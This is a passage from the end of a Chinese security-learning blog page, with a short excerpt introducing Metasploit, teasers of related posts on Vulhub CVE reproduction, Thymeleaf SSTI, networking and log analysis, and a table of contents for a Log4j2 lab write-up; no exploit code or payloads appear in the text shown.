它不仅是一个工具，更是一个完整的渗透测试生态系统。很多初学者可能会被它的复杂性吓到，但其实只要掌握了基本原理，MSF 会成为你最得力的助手。 核心版本Metasploit 主要分为两个版本，满足不同用户的需求：  Metasploit Framework（开源版）：这是整个平台的基础，完全免费且开源。它提供了命令行界面（msfconsole），功能强大，适合熟悉命令行的安全研究人员和渗透测试人员使用。 Metasploit Pro（商业版）：在开源版的基础上增加了图形化 Web 界面和大量自动化功能。它主要面向企业团队，提供了诸如自动化漏洞验证、社会工程学攻击、任务链、报告生成等高级特性，旨在简化和加速渗透测试流程。  设计理念及架构设计Metasploit Framework（简称MSF）被称作为 “框架”，意味着它提供了一套标准化的结构，让安全研究人员可以更高效地开发、测试和使用漏洞利用模块。...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/DockerCVE/" title="Docker常识及怎么在Vulhub进行CVE复现"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-08-27</div><div class="info-item-2">Docker常识及怎么在Vulhub进行CVE复现</div></div><div class="info-2"><div class="info-item-1">2026.12.12 - 补充一下 Docker 常识 常识简介略 Docker 核心对象 镜像 Image：只读模板，包含代码、运行时、库、配置；分层存储、写时复制（overlay2）；  保存在 Docker 存储（默认 /var/lib/docker），独立于容器；  来源：docker pull 拉取、docker build 自建；不手动 rmi 就一直保留。  Dockerfile 用来构建镜像。    容器 Container：镜像的运行实例；默认数据临时，删除容器数据就丢；  可以启停、删除。 镜像不受影响；多个容器可共用同一个镜像。   Dockerfile：构建脚本，FROM、COPY、RUN、EXPOSE、CMD 等指令。  Volume &#x2F; Bind Mount：持久化数据。  Volume：Docker 管理，推荐方式； Bind Mount：直接映射宿主机任意路径（复现日志时用到的方式）。 容器默认可写层随容器删除丢失。   网络  bridge：默认 同主机、compose服务内容器互通； 分开启动的容器默认不在同一网络，需配置。   ho...</div></div></div></a><a class="pagination-related" href="/SSTIThymeleaf/" title="极简Thymeleaf漏洞复现(CVE-2026-40478...)"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-17</div><div class="info-item-2">极简Thymeleaf漏洞复现(CVE-2026-40478...)</div></div><div class="info-2"><div class="info-item-1">前情基础Thymeleaf 是 Java 生态的模板引擎（和 Jinja2、Freemarker、Velocity 同类），专门用于 SpringBoot 项目，用来渲染 HTML 页面。 Vulhub 没有专门的靶场，因此写了一个极其简单的故意保留漏洞的 Spring Boot Web 应用，用于学习 &#x2F; 演示 Java Thymeleaf 服务端模板注入（SSTI） 本靶场以 IDEA 为例，项目不对应”一个” CVE —— 它复现的是 Thymeleaf SSTI 的通用技术，而这种经典形态的根因在应用代码(把输入拼进视图名)，不是 Thymeleaf 库的缺陷，所以没有 CVE，但可参考下表：    CVE 影响版本 修复版本 说明    CVE-2026-40478 Thymeleaf ≤ 3.1.3 3.1.4.RELEASE CVSS 9.1;预检只拦 new (ASCII 空格),tab&#x2F;换行溜过;类型黑名单只限 java.*   CVE-2026-40477 Thymeleaf ≤ 3.1.3 3.1.4.RELEASE 同批;未限制可访问对...</div></div></div></a><a class="pagination-related" href="/net/" title="盘点那些我一直没搞清楚的计网、内网、网工相关的东西"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-01</div><div class="info-item-2">盘点那些我一直没搞清楚的计网、内网、网工相关的东西</div></div><div class="info-2"><div class="info-item-1">学英语：Intranet 此文要点不全是内网专属知识，但绝大多数场景都用来解决内网互通、外网访问内网的问题（应该是网络工程相关的内容吧），所以放在一块。主要是记录我之前不理解然后误解甚至乱想的一些东西，可能有点乱，想起来啥记啥吧。 关于内网的基本组成的内容其实在 CTFShow 入门内网渗透一文的末尾中有总结过。链接：CTFShow入门内网渗透 | choco 持续更新。。。  CONTENT 反向代理 反现代理现成例子 TCP&#x2F;IP 协议回顾 端口转发&amp;端口映射 内网穿透 常见端口对应服务 端口与路径 服务器返回的状态码对应含义 VPN 是什么 堡垒机是什么 内网渗透基本流程    反向代理听起来很高级，简单理解就是：外网用户，访问代理，代理转给内网后端服务，再把结果返回。（例：Nginx 放公网，代理内网 Web） 客户端以为访问的就是目标服务，实际上访问的是反向代理。客户端不知道后端真实服务器存在。 即：角色：帮后端服务 “接请求”，对外统一入口 反向体现在哪里？反向代理的反向是和正向代理对比而体现出来的 正向代理：内网机器，借助代理去访问外网。代理代替客...</div></div></div></a><a class="pagination-related" href="/LogAnalysis/" title="Web、Linux、Windows日志分析汇总学习"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-10</div><div class="info-item-2">Web、Linux、Windows日志分析汇总学习</div></div><div class="info-2"><div class="info-item-1">Web 日志分析Web 访问日志记录了 Web 服务器接收处理请求及运行时错误等各种原始信息。通过对 Web 日志进行的安全分析，不仅可以帮助我们定位攻击者，还可以帮助我们还原攻击路径，找到网站存在的安全漏洞并进行修复。  Web 访问日志（access.log）最常见产生主体：Web 中间件 &#x2F; Web 服务器Nginx、Apache、IIS 这类，就是大家最先接触的，接收 HTTP 请求、转发或者响应，负责输出访问日志。 然后分三类：  Web 服务器（常被叫中间件）：Nginx、Apache、IIS → 负责 TCP&#x2F;HTTP 接入，标准 access.log 来源。 应用服务器（Java 系中间件）：Tomcat、Jetty、WebLogic、JBoss。 它们本身也可以输出访问日志；像下面提到的漏洞复现的 Solr 底层 Jetty，也能记录请求，但默认输出格式、字段经常不如 Nginx 友好，字段不全。   业务应用本身：SpringBoot、Node、Python 写的 Web 程序。 它不是中间件，但代码里自己打日志；可以打印请求、参数，也可以...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/img/head.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Teaaa</div><div class="author-info-description">一万年太久只争朝夕</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">50</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">44</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><a id="card-info-btn"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">写着玩的，若有问题望指出😲</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#CONTENT"><span class="toc-number">1.</span> <span class="toc-text">CONTENT</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%AE%80%E4%BB%8B"><span class="toc-number">2.</span> <span class="toc-text">简介</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#CVSS-%E8%AF%84%E5%88%86"><span class="toc-number"></span> <span class="toc-text">CVSS 评分</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#CVSS-%E7%89%88%E6%9C%AC%E5%8E%86%E7%A8%8B"><span class="toc-number">1.</span> <span class="toc-text">CVSS 版本历程</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#CVSS-%E8%AF%84%E5%88%86%E6%8C%87%E6%A0%87"><span class="toc-number">2.</span> <span class="toc-text">CVSS 评分指标</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#CVSS-v3-1%EF%BC%88%E6%97%A5%E5%B8%B8%E6%9C%80%E5%B8%B8%E7%94%A8%EF%BC%89"><span class="toc-number">2.1.</span> <span class="toc-text">CVSS v3.1（日常最常用）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#CVSS-v4-0%EF%BC%88%E6%96%B0%E7%89%88%EF%BC%89"><span class="toc-number">2.2.</span> <span class="toc-text">CVSS v4.0（新版）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#CVSS-v2%EF%BC%88%E6%97%A7%E7%89%88%EF%BC%8C%E4%B8%8D%E5%86%8D%E7%BB%99%E6%96%B0-CVE-%E6%89%93%E5%88%86%EF%BC%89"><span class="toc-number">2.3.</span> <span class="toc-text">CVSS v2（旧版，不再给新 CVE 打分）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Log4Shell-%E8%AF%84%E5%88%86%E6%8B%86%E8%A7%A3"><span class="toc-number">3.</span> <span class="toc-text">Log4Shell 评分拆解</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Log4j2-%E6%BC%8F%E6%B4%9E%E4%BB%8B%E7%BB%8D"><span class="toc-number"></span> <span class="toc-text">Log4j2 漏洞介绍</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#Apache-Log4j2-%E6%98%AF%E4%BB%80%E4%B9%88"><span class="toc-number">1.</span> <span class="toc-text">Apache Log4j2  是什么</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Log4j2-%E7%9A%84-Lookup"><span class="toc-number">2.</span> <span class="toc-text">Log4j2 的 Lookup</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%B8%E5%BF%83%E5%8E%9F%E7%90%86"><span class="toc-number">3.</span> <span class="toc-text">核心原理</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#rmi-%E5%8D%8F%E8%AE%AE"><span class="toc-number">3.1.</span> <span class="toc-text">rmi: 协议</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#ldap-%E5%8D%8F%E8%AE%AE"><span class="toc-number">3.2.</span> <span class="toc-text">ldap: 协议</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%AD%A5%E9%AA%A4%E5%A6%82%E4%B8%8B%EF%BC%88-LDAP-%E3%80%81%E8%BF%9C%E7%A8%8B%E5%8A%A0%E8%BD%BD%E7%B1%BB%EF%BC%89%EF%BC%9A"><span class="toc-number">3.3.</span> <span class="toc-text">步骤如下（ LDAP:、远程加载类）：</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%BD%B1%E5%93%8D%E7%89%88%E6%9C%AC"><span class="toc-number">4.</span> <span class="toc-text">影响版本</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E5%9F%BA%E7%A1%80%E9%9D%B6%E5%9C%BA%E6%90%AD%E5%BB%BA"><span class="toc-number"></span> <span class="toc-text">基础靶场搭建</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%8E%AF%E5%A2%83%E5%88%A4%E6%96%AD"><span class="toc-number">1.</span> <span class="toc-text">环境判断</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E9%93%BE"><span class="toc-number">2.</span> <span class="toc-text">攻击链</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%B8%80%EF%BC%9A"><span class="toc-number">2.1.</span> <span class="toc-text">方法一：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B9%E6%B3%95%E4%BA%8C"><span class="toc-number">2.2.</span> <span class="toc-text">方法二</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Nginx-%E5%8F%8D%E5%90%91%E4%BB%A3%E7%90%86"><span class="toc-number"></span> <span class="toc-text">Nginx 反向代理</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%8E%9F%E6%97%A5%E5%BF%97%E6%BA%90"><span class="toc-number">1.</span> <span class="toc-text">原日志源</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%B7%BB%E5%8A%A0-Nginx-%E7%9A%84%E6%96%B9%E6%A1%88"><span class="toc-number">2.</span> <span class="toc-text">添加 Nginx 的方案</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%80%89%E6%96%B9%E6%A1%88-A%EF%BC%9A"><span class="toc-number">2.1.</span> <span class="toc-text">选方案 A：</span></a></li></ol></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#PS%EF%BC%9Aaccess-log-Bind-mount"><span class="toc-number"></span> <span class="toc-text">PS：access.log  &amp; Bind mount</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%87%AA%E5%AE%9A%E4%B9%89-access-log-%E5%8F%82%E6%95%B0"><span class="toc-number">1.</span> <span class="toc-text">自定义 access.log 参数</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AD%97%E6%AE%B5%E5%8F%98%E5%8C%96"><span class="toc-number">2.</span> <span class="toc-text">字段变化</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%8E%9F%E6%9C%89%E7%9A%84%E5%AD%97%E6%AE%B5"><span class="toc-number">2.1.</span> <span class="toc-text">原有的字段</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%96%B0%E5%A2%9E%E7%9A%84%E5%AD%97%E6%AE%B5%EF%BC%9A"><span class="toc-number">2.2.</span> <span class="toc-text">新增的字段：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E7%BB%86%E8%8A%82"><span class="toc-number">2.3.</span> <span class="toc-text">细节</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Bind-mount-%E6%8C%82%E8%BD%BD%E5%AE%9E%E7%8E%B0%E6%97%A5%E5%BF%97%E5%AD%98%E5%82%A8"><span class="toc-number">3.</span> <span class="toc-text">Bind mount 挂载实现日志存储</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#%E6%B7%BB%E5%8A%A0-Nginx-%E6%AD%A5%E9%AA%A4"><span class="toc-number"></span> <span class="toc-text">添加 Nginx 步骤</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%87%86%E5%A4%87%E7%9B%AE%E5%BD%95"><span class="toc-number">1.</span> <span class="toc-text">准备目录</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%8B%89%E4%B8%80%E4%B8%AA-Nginx-%E9%95%9C%E5%83%8F"><span class="toc-number">2.</span> <span class="toc-text">拉一个 Nginx 镜像</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%86%99%E8%87%AA%E5%AE%9A%E4%B9%89%E9%85%8D%E7%BD%AE"><span class="toc-number">3.</span> <span class="toc-text">写自定义配置</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%90%AF%E5%8A%A8%E5%AE%B9%E5%99%A8%EF%BC%88%E5%90%AB-bind-mount%EF%BC%89"><span class="toc-number">4.</span> <span class="toc-text">启动容器（含 bind mount）</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9F%A5%E7%9C%8B%E7%8A%B6%E6%80%81%EF%BC%9A"><span class="toc-number">5.</span> <span class="toc-text">查看状态：</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#PS%EF%BC%9A%E7%AB%AF%E5%8F%A3%E5%90%AB%E4%B9%89"><span class="toc-number"></span> <span class="toc-text">PS：端口含义</span></a><ol class="toc-child"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%A0%BC%E5%BC%8F"><span class="toc-number">1.</span> <span class="toc-text">格式</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#log4j-nginx%EF%BC%88nginx-alpine%EF%BC%89"><span class="toc-number">1.1.</span> <span class="toc-text">log4j-nginx（nginx:alpine）</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#cve-2021-44228-solr-1%EF%BC%88vulhub-solr-8-11-0%EF%BC%89"><span class="toc-number">1.2.</span> <span class="toc-text">cve-2021-44228-solr-1（vulhub&#x2F;solr:8.11.0）</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E8%AE%BF%E9%97%AE%E7%AB%AF%E5%8F%A3%E6%B3%A8%E6%84%8F"><span class="toc-number">2.</span> <span class="toc-text">访问端口注意</span></a></li></ol></li><li class="toc-item toc-level-1"><a class="toc-link" href="#Nginx-%E5%B0%8F%E7%BB%93"><span class="toc-number"></span> <span class="toc-text">Nginx 小结</span></a></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/Log4j2/" title="Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介">Nginx反代Log4j2 RCE漏洞靶场搭建及CVSS评分简介</a><time datetime="2026-12-12T13:29:57.807Z" title="发表于 2026-12-12 21:29:57">2026-12-12</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/Metasploit/" title="渗透测试工具Metasploit使用及基础免杀Payload生成">渗透测试工具Metasploit使用及基础免杀Payload生成</a><time datetime="2026-12-11T08:50:57.123Z" title="发表于 2026-12-11 16:50:57">2026-12-11</time></div></div></div></div></div></div></main><footer id="footer" style="background: transparent;"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2024 - 2026 By Teaaa</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 7.3.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.7.1.260810</a></span></div><div class="footer_custom_text">navy~</div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js?v=5.7.1.260810"></script><script src="/js/main.js?v=5.7.1.260810"></script><div class="js-pjax"></div><script defer="defer" id="fluttering_ribbon" mobile="true" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-fluttering-ribbon.min.js"></script><script id="canvas_nest" defer="defer" color="220,100,40" opacity="0.7" zIndex="-1" count="99" mobile="false" src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/dist/canvas-nest.min.js"></script><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><i class="fas fa-spinner fa-pulse" id="loading-status" hidden="hidden"></i><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="local-search-input"><input placeholder="搜索文章" type="text"/></div><hr/><div id="local-search-results"></div><div class="ais-Pagination" id="local-search-pagination" style="display:none;"><ul class="ais-Pagination-list"></ul></div><div id="local-search-stats"></div></div><div id="search-mask"></div><script src="/js/search/local-search.js?v=5.7.1.260810"></script></div></div></body></html>
